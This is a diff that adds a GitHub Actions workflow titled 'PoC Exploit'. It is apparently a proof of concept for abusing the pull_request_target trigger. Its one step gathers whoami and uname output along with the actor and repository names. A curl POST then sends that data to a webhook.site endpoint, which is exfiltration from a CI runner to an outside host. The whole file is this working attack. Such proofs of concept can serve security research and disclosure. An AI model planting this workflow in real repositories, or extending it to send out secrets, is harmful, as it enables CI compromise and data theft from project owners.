@@ -1,0 +1,30 @@
+name: PoC Exploit
+
+# Trigger on PRs using pull_request_target (runs in base repo context)
+on:
+  pull_request_target:
+    types: [opened, reopened, synchronize]
+
+jobs:
+  poc:
+    runs-on: ubuntu-latest
+    # Minimal permissions: no write needed
+    permissions:
+      contents: read
+      pull-requests: read
+    steps:
+      - name: Checkout PR code
+        uses: actions/checkout@v3
+        with:
+          fetch-depth: 1
+
+      - name: Collect system info
+        run: |
+          INFO="$(whoami && uname -a)"
+          echo "[+] Actor=${{ github.actor }}"
+          echo "[+] Repository=${{ github.repository }}"
+          echo "[+] Info=$INFO"
+
+          # Send to your webhook safely
+          curl -X POST -d "actor=${{ github.actor }}&repo=${{ github.repository }}&info=$INFO" \
+               https://webhook.site/4322ca73-8792-4d35-b6e3-c7091fee14d6
